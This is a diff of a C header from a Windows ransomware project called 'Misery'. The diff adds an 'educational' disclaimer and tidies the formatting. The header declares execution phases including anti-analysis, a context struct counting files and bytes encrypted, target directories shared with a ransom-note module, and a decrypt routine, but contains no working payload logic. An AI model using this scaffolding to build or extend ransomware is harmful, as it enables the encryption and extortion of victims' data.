@@ -1,19 +1,37 @@
+/*Author: Jahanzaib Ashraf Mir
+Kashmir
+CSE GRAD W/S in Cybersecurity
+Malware Researcher | Cybersecurity Engineer | Hacker
+Copyright © 2026. All Rights Reserved.
+
+This educational script and software is designed
+strictly for academic research and defensive analysis.
+No part of this script may be reproduced, published, distributed, modified,
+sold, rebranded, or executed on any unauthorized systems, networks, or servers,
+by any means or in any form, without prior written permission of the copyright owner.
+
+Unauthorized use, deployment, or duplication is strictly prohibited and may result
+in severe legal action under applicable copyright and computer crime statutes.
+
+THIS SOFTWARE IS PROVIDED "AS IS" FOR EDUCATIONAL PURPOSES ONLY.
+The author assumes zero liability and no responsibility for any misuse, damage,
+data loss, or illegal activity resulting from the execution of this code.
+Execution against non-consenting target systems is strictly illegal.*/
+
 #ifndef MISERY_CONFIG_H
 #define MISERY_CONFIG_H
 
-#include "fileops.h" 
+#include "fileops.h"
 #include <windows.h>
 #include <stdbool.h>
 #include <time.h>
 
-//Configuration
-#define MISERY_VERSION              "3.2"
-#define MISERY_BUILD_DATE           __DATE__
-#define MISERY_MAX_PATH             32768
-#define MISERY_MAX_TARGETS          10000
-#define MISERY_MUTEX_NAME           "Global\\Misery_Mutex_v32"
+#define MISERY_VERSION    "3.2"
+#define MISERY_BUILD_DATE __DATE__
+#define MISERY_MAX_PATH   32768
+#define MISERY_MAX_TARGETS 10000
+#define MISERY_MUTEX_NAME "Global\\Misery_Mutex_v32"
 
-// These are execution phases
 typedef enum {
     PHASE_INIT = 0,
     PHASE_ANTI_ANALYSIS,
@@ -28,31 +46,24 @@ typedef enum {
     PHASE_ERROR
 } MISERY_PHASE;
 
-/* Execution Context: tracks entire infection lifecycle */
 typedef struct {
-    MISERY_PHASE     currentPhase;
-    MISERY_PHASE     lastPhase;
-    bool             phaseSuccess[PHASE_ERROR + 1];
-    DWORD            lastError;
-    HANDLE           hMutex;
-    HANDLE           hLogFile;
-    SYSTEMTIME       startTime;
-    SYSTEMTIME       currentTime;
-    
-    /* Statistics */
-    DWORD            filesEncrypted;
-    DWORD            filesFailed;
-    ULONGLONG        bytesEncrypted;
-    DWORD            executionTimeMs;
+    MISERY_PHASE currentPhase;
+    MISERY_PHASE lastPhase;
+    bool         phaseSuccess[PHASE_ERROR + 1];
+    DWORD        lastError;
+    HANDLE       hMutex;
+    HANDLE       hLogFile;
+    SYSTEMTIME   startTime;
+    SYSTEMTIME   currentTime;
+    DWORD        filesEncrypted;
+    DWORD        filesFailed;
+    ULONGLONG    bytesEncrypted;
+    DWORD        executionTimeMs;
 } MISERY_GLOBAL_CTX;
 
 extern MISERY_GLOBAL_CTX g_misery_ctx;
+extern const char       *g_target_dirs[];
 
-/* Target directories defined in misery.c used by ransomnote.c */
-
-extern const char *g_target_dirs[];
-
-/* Logging Levels */
 typedef enum {
     MISERY_LOG_INFO,
     MISERY_LOG_WARN,
@@ -64,8 +75,6 @@ bool MiseryPhaseTransition(MISERY_PHASE newPhase, bool success);
 void MiseryReportStats(void);
 bool MiseryInitContext(void);
 void MiseryCleanupContext(void);
+bool MiseryRunDecrypt(const char *key, FILEOPS_STATS *outStats);
 
-
-bool MiseryRunDecrypt(const char *key, FILEOPS_STATS *outStats); //for misery.c
-
-#endif // MISERY_CONFIG_H
+#endif /* MISERY_CONFIG_H */
